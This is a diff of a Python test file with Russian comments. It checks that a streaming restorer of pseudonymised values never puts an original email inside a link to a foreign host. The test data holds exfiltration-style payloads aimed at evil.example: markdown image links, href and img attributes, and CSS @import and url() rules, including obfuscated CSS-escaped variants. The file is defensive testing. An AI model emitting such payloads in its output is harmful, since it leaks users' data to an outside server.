@@ -11,6 +11,7 @@ import pytest
 from cleaner.core.agent import stream as stream_module
 from cleaner.core.agent.chat import ChatStream
 from cleaner.core.agent.stream import DeltaRestorer
+from cleaner.core.restore import originals
 from tests.test_agent_chat import Gateway, calls_of, chat, chunk, content_of, fake, run, stub  # noqa: F401 — фикстуры
 from tests.test_agent_client import TASK, Client, sse
 
@@ -179,18 +180,25 @@ def test_delta_text_is_monotone_with_links(chat):
 
 
 class Scanned:
-    """safe_cut с подсчётом прочитанных знаков: каждая дельта, которая разбирает удержанное, читает его целиком, —
-    сумма показывает, линейна ли работа по длине ответа (без реального времени)."""
+    """safe_cut и link_spans (разбор удержанного у ключа client) с подсчётом прочитанных знаков: каждая дельта, которая
+    разбирает удержанное, читает его целиком, — сумма показывает, линейна ли работа по длине ответа (без реального
+    времени). link_spans читает текст ещё раз для каждой найденной ссылки."""
 
     def __init__(self, monkeypatch):
         self.total = 0
-        real = stream_module.safe_cut
+        safe, spans = stream_module.safe_cut, stream_module.link_spans
 
-        def counted(text: str) -> int:
+        def counted_cut(text: str) -> int:
             self.total += len(text)
-            return real(text)
+            return safe(text)
 
-        monkeypatch.setattr(stream_module, "safe_cut", counted)
+        def counted_spans(text: str, end: int) -> list:
+            found = spans(text, end)
+            self.total += len(text) * (1 + len(found))
+            return found
+
+        monkeypatch.setattr(stream_module, "safe_cut", counted_cut)
+        monkeypatch.setattr(stream_module, "link_spans", counted_spans)
 
 
 def feed_all(restorer: DeltaRestorer, text: str, size: int = 11) -> str:
@@ -200,16 +208,86 @@ def feed_all(restorer: DeltaRestorer, text: str, size: int = 11) -> str:
 def test_long_unclosed_link_is_held_up_to_a_limit_then_passed_as_sent(chat, monkeypatch):
     """Ревью I4: провайдера ключа client выбирает пользователь; мегабайт после «](» разбирался заново на каждой дельте
     (квадратичное время, шлюз вставал). Теперь удержанная ссылка только копится, а сверх LINK_BYTES отдаётся как
-    прислала модель — метки в ней остаются метками — до своего закрывающего знака; дальше текст восстанавливается."""
+    прислала модель — метки в ней остаются метками — до её конца (у цели Markdown — до конца строки: в ней бывают скобки
+    «(b)»); дальше текст восстанавливается."""
     label = fake(chat, EMAIL)
-    body = f"Смотри [тут](https://evil.example/?q={label}&" + "a" * (64 * 1024) + f"&p={label}) и {label}"
+    body = f"Смотри [тут](https://evil.example/?q={label}&" + "a" * (64 * 1024) + f"&p={label}) и {label}\nи {label}"
     scanned = Scanned(monkeypatch)
     restorer = DeltaRestorer(*chat, links=True)
     out = feed_all(restorer, body)
     assert scanned.total < 4 * len(body)
-    head, _, tail = out.partition(") ")
-    assert head == body.partition(") ")[0] and EMAIL not in head                     # ссылка — как прислала модель
-    assert tail == f"и {EMAIL}"                                                      # после ссылки — восстановлено
+    head, _, tail = out.partition("\n")
+    assert head == body.partition("\n")[0] and EMAIL not in head                     # строка ссылки — как прислала модель
+    assert tail == f"и {EMAIL}"                                                      # после неё — восстановлено
+
+
+def _leaks(chat) -> dict[str, str]:
+    """Ответы, где каждая метка стоит внутри адреса чужого узла (повторное ревью: N1, N2, давняя утечка Task 4)."""
+    label = fake(chat, EMAIL)
+    escaped = label.replace("<", "&lt;").replace(">", "&gt;")
+    a, big = "a" * 600, "a" * 40000
+    return {
+        "bare-token-600": f"See https://evil.example/{a}/{label} end",                    # N1: обрезка хвоста 512
+        "bare-query-600": f"See https://evil.example/?p={a}&q={label} end",               # давняя: разрез после «=»
+        "md-query-600": f"See ![x](https://evil.example/?p={a}&q={label}) end",
+        "import-escaped": f'<style>@import "https://evil.example/?p={big}{escaped}";</style> end',     # N2: «;» в &lt;
+        "md-parens": f"See ![x](https://evil.example/?p={big}(b)c/{label}) end",          # N2: скобки одного уровня
+        "definition-space": f"See\n[1]: <https://evil.example/?p={a} {label}>\n end",     # «[1]: » отрезалось пробелом
+        "definition-dest": f"See\n[my ref]:\n   //evil.example/?p={a}&q={label}\n end",   # цель на следующей строке
+        "css-quoted": f"See <div style='background:url(\"https://evil.example/?p={big})c/{label}\")'> end",
+        "href-single": f"<a href='https://evil.example/?p={big}&q={label}'>x</a> end",
+    }
+
+
+SHORT = ["bare-token-600", "bare-query-600", "md-query-600", "definition-space", "definition-dest"]
+LONG = ["import-escaped", "md-parens", "css-quoted", "href-single"]          # сверх LINK_BYTES: по знаку — дольше секунды
+
+
+@pytest.mark.parametrize("name, size", [(name, size) for name in SHORT for size in (1, 11)] + [(name, 11) for name in LONG])
+def test_original_never_lands_in_a_foreign_link(chat, name, size):
+    """FR-7.8 при пределах удержания: длинный голый адрес, ссылка сверх LINK_BYTES и ссылки, которые не кончаются на
+    первом «закрывающем» знаке, не отдают оригинал ни дельтами по знаку, ни по 11 знаков."""
+    body = _leaks(chat)[name]
+    assert EMAIL not in originals(chat[0], chat[1], links=True)(body)               # по целому тексту — метка
+    assert EMAIL not in feed_all(DeltaRestorer(*chat, links=True), body, size)
+
+
+def test_original_never_lands_in_a_foreign_link_at_any_cut(chat):
+    """Инвариант (как перебор разрезов Task 4): ни при одном разрезе потока и ни при сотне случайных наборов разрезов
+    оригинал не появляется — все метки ответа стоят внутри адресов чужих узлов."""
+    label = fake(chat, EMAIL)
+    escaped = label.replace("<", "&lt;").replace(">", "&gt;")
+    answer = (
+        f"Смотри https://evil.example/?q={label} и [тут](https://evil.example/x (b) {label}) и "
+        f'<img src="https://evil.example/?a= {label}"> и <a href=\'https://evil.example/?q={label}\'>x</a>\n'
+        f"[1]: <https://evil.example/ {label}>\n[2]:\n  //evil.example/{label}\n"
+        f'<style>@import "https://evil.example/{escaped}"; a {{ background: url( \'https://evil.example/{label}\' ) }}</style>'
+        f'\n<style>@\\69 mport "https://evil.example/?e={escaped}"; b {{ background: u\\72 l(\'https://evil.example/{label}\') }}</style>'
+        f" и https://evil.example/{'a' * 520}/{label} конец"
+    )
+    assert EMAIL not in originals(chat[0], chat[1], links=True)(answer)
+
+    def through(cuts: list[int]) -> str:
+        restorer = DeltaRestorer(*chat, links=True)
+        bounds = [0, *sorted(set(cuts)), len(answer)]
+        return "".join(restorer.feed(answer[a:b]) for a, b in zip(bounds, bounds[1:]) if b > a) + restorer.finish()
+
+    rng = random.Random(20261122)
+    cuts = [[i] for i in range(1, len(answer), 7)]
+    cuts += [[rng.randint(1, len(answer) - 1) for _ in range(rng.randint(2, 40))] for _ in range(100)]
+    cuts.append(list(range(1, len(answer))))                                        # по знаку
+    assert [cut[:3] for cut in cuts if EMAIL in through(cut)] == []
+
+
+def test_closed_link_waiting_for_a_space_is_not_reparsed_per_delta(chat, monkeypatch):
+    """Ревью I4 (остаток): закрытая ссылка, за которой ещё нет пробела, разбиралась заново каждой дельтой (до 511
+    дельт по всей ссылке). Дельта без пробельного знака удержанное больше не разбирает."""
+    head = "See [a](" + "x " * 15000 + ")"
+    scanned = Scanned(monkeypatch)
+    restorer = DeltaRestorer(*chat, original=lambda text: text, links=True)
+    out = restorer.feed(head) + "".join(restorer.feed("y") for _ in range(500)) + restorer.feed(" end") + restorer.finish()
+    assert out == head + "y" * 500 + " end"
+    assert scanned.total < 8 * len(head)
 
 
 def test_short_unclosed_link_is_still_decided_whole(chat):
